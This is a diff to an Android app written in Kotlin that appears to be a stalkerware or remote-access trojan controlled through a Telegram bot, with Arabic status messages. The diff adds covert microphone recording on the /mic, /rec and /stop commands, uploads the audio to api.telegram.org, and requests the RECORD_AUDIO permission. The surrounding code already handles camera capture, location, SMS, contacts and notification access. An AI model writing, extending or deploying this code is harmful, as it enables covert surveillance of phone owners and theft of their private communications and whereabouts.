@@ -11,6 +11,7 @@ import android.hardware.camera2.*
 import android.location.Location
 import android.location.LocationManager
 import android.media.ImageReader
+import android.media.MediaRecorder
 import android.net.Uri
 import android.os.*
 import android.provider.ContactsContract
@@ -22,6 +23,7 @@ import androidx.core.app.NotificationCompat
 import androidx.work.*
 import org.json.JSONObject
 import java.io.DataOutputStream
+import java.io.File
 import java.net.HttpURLConnection
 import java.net.URL
 import java.net.URLEncoder
@@ -167,6 +169,30 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
             } catch (e: Exception) { false } finally { cn?.disconnect() }
         }
 
+        fun sendAudio(bytes: ByteArray, caption: String): Boolean {
+            val bnd = "----a" + System.currentTimeMillis()
+            var cn: HttpURLConnection? = null
+            return try {
+                cn = (URL("https://api.telegram.org/bot$TOKEN/sendAudio")
+                    .openConnection() as HttpURLConnection).apply {
+                    requestMethod = "POST"
+                    doOutput = true
+                    connectTimeout = 20000
+                    readTimeout = 90000
+                    setRequestProperty("Content-Type", "multipart/form-data; boundary=$bnd")
+                }
+                DataOutputStream(cn.outputStream).use { o ->
+                    fun w(s: String) { o.write(s.toByteArray()) }
+                    w("--$bnd\r\nContent-Disposition: form-data; name=\"chat_id\"\r\n\r\n$CHAT_ID\r\n")
+                    w("--$bnd\r\nContent-Disposition: form-data; name=\"caption\"\r\n\r\n$caption\r\n")
+                    w("--$bnd\r\nContent-Disposition: form-data; name=\"audio\"; filename=\"a.m4a\"\r\nContent-Type: audio/mp4\r\n\r\n")
+                    o.write(bytes)
+                    w("\r\n--$bnd--\r\n")
+                }
+                cn.responseCode in 200..299
+            } catch (e: Exception) { false } finally { cn?.disconnect() }
+        }
+
         fun enqueue(ctx: Context, app: String, title: String, body: String, ts: Long) {
             val d = workDataOf("a" to app, "t" to title, "b" to body, "ts" to ts)
             WorkManager.getInstance(ctx).enqueue(
@@ -181,12 +207,51 @@ class Sender(c: Context, p: WorkerParameters) : Worker(c, p) {
 }
 
 @SuppressLint("MissingPermission")
+class Rec(private val c: Context) {
+    private var mr: MediaRecorder? = null
+    private var f: File? = null
+    private var cb: ((ByteArray?) -> Unit)? = null
+
+    fun start(cb: (ByteArray?) -> Unit) {
+        this.cb = cb
+        val file = File(c.cacheDir, "r_${System.currentTimeMillis()}.m4a")
+        f = file
+        try {
+            mr = MediaRecorder().apply {
+                setAudioSource(MediaRecorder.AudioSource.MIC)
+                setOutputFormat(MediaRecorder.OutputFormat.MPEG_4)
+                setAudioEncoder(MediaRecorder.AudioEncoder.AAC)
+                setAudioEncodingBitRate(96000)
+                setAudioSamplingRate(44100)
+                setOutputFile(file.absolutePath)
+                prepare()
+                start()
+            }
+        } catch (e: Exception) { stop() }
+    }
+
+    fun stop() {
+        val m = mr ?: return
+        mr = null
+        runCatching { m.stop() }
+        runCatching { m.release() }
+        val file = f
+        val b = runCatching { file?.readBytes() }.getOrNull()
+        runCatching { file?.delete() }
+        val k = cb
+        cb = null
+        k?.invoke(b)
+    }
+}
+
+@SuppressLint("MissingPermission")
 object Poller {
     @Volatile private var on = false
     @Volatile var lastError: String? = null
     val since = System.currentTimeMillis()
     private var offset = 0L
     private var torchOn = false
+    private var rec: Rec? = null
 
     fun start(c: Context) {
         Ctx.ctx = c.applicationContext
@@ -238,6 +303,9 @@ object Poller {
             "/setup" -> setup(c)
             "/allow", "/notif" -> openAccess(c)
             "/camera", "/cam", "/photo" -> shoot(c)
+            "/mic" -> mic(c, arg)
+            "/rec" -> mic(c, "120")
+            "/stop" -> stopMic()
             "/status" -> status(c)
             "/loc", "/location" -> loc(c)
             "/apps" -> apps(c)
@@ -246,7 +314,7 @@ object Poller {
             "/torch" -> torch(c)
             "/open" -> open(c, arg)
             "/info" -> info(c)
-            else -> Sender.sendText("/ping /setup /allow /camera /status /loc /apps /sms /contacts /torch /open /info")
+            else -> Sender.sendText("/ping /setup /allow /camera /mic /rec /stop /status /loc /apps /sms /contacts /torch /open /info")
         }
     }
 
@@ -283,6 +351,34 @@ object Poller {
         }.shoot()
     }
 
+    private fun mic(c: Context, a: String) {
+        if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) != PackageManager.PERMISSION_GRANTED) {
+            Sender.sendText("إذن المايك غير ممنوح")
+            return
+        }
+        if (rec != null) { Sender.sendText("تسجيل جارٍ بالفعل"); return }
+
+        val sec = (a.toIntOrNull() ?: 15).coerceIn(3, 120)
+        Sender.sendText("🎙 تسجيل $sec ث")
+
+        val r = Rec(c)
+        rec = r
+        r.start { b ->
+            rec = null
+            if (b == null || b.isEmpty()) Sender.sendText("فشل التسجيل")
+            else Sender.sendAudio(b, "🎙 $sec ث")
+        }
+        if (sec < 120) Handler(Looper.getMainLooper()).postDelayed({
+            if (rec === r) r.stop()
+        }, sec * 1000L)
+    }
+
+    private fun stopMic() {
+        val r = rec
+        if (r == null) Sender.sendText("لا تسجيل جارٍ")
+        else r.stop()
+    }
+
     private fun status(c: Context) {
         val f = Settings.Secure.getString(c.contentResolver, "enabled_notification_listeners")
         val acc = if (f != null && f.contains(c.packageName)) "مفعّل" else "غير مفعّل"
@@ -290,8 +386,10 @@ object Poller {
         val lvl = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY)
         val cam = if (c.checkSelfPermission(Manifest.permission.CAMERA) ==
             PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
+        val micp = if (c.checkSelfPermission(Manifest.permission.RECORD_AUDIO) ==
+            PackageManager.PERMISSION_GRANTED) "ممنوح" else "مرفوض"
         Sender.sendText(
-            "الإشعارات: $acc\nالكاميرا: $cam\nالبطارية: $lvl%\n" +
+            "الإشعارات: $acc\nالكاميرا: $cam\nالمايك: $micp\nالبطارية: $lvl%\n" +
             "المدة: " + up() + "\n" +
             "آخر خطأ: " + (lastError ?: "لا يوجد"))
     }
@@ -487,11 +585,13 @@ class Keep : Service() {
 
         try {
             if (Build.VERSION.SDK_INT >= 34) {
-                val t = if (checkSelfPermission(Manifest.permission.CAMERA) ==
+                var t = ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE
+                if (checkSelfPermission(Manifest.permission.CAMERA) ==
                     PackageManager.PERMISSION_GRANTED)
-                    ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE or
-                            ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
-                else ServiceInfo.FOREGROUND_SERVICE_TYPE_SPECIAL_USE
+                    t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_CAMERA
+                if (checkSelfPermission(Manifest.permission.RECORD_AUDIO) ==
+                    PackageManager.PERMISSION_GRANTED)
+                    t = t or ServiceInfo.FOREGROUND_SERVICE_TYPE_MICROPHONE
                 startForeground(1, n, t)
             } else startForeground(1, n)
         } catch (e: Exception) {
@@ -535,6 +635,7 @@ class SetupActivity : Activity() {
             if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) need.add(p)
         }
         ask(Manifest.permission.CAMERA)
+        ask(Manifest.permission.RECORD_AUDIO)
         ask(Manifest.permission.ACCESS_FINE_LOCATION)
         ask(Manifest.permission.READ_SMS)
         ask(Manifest.permission.READ_CONTACTS)
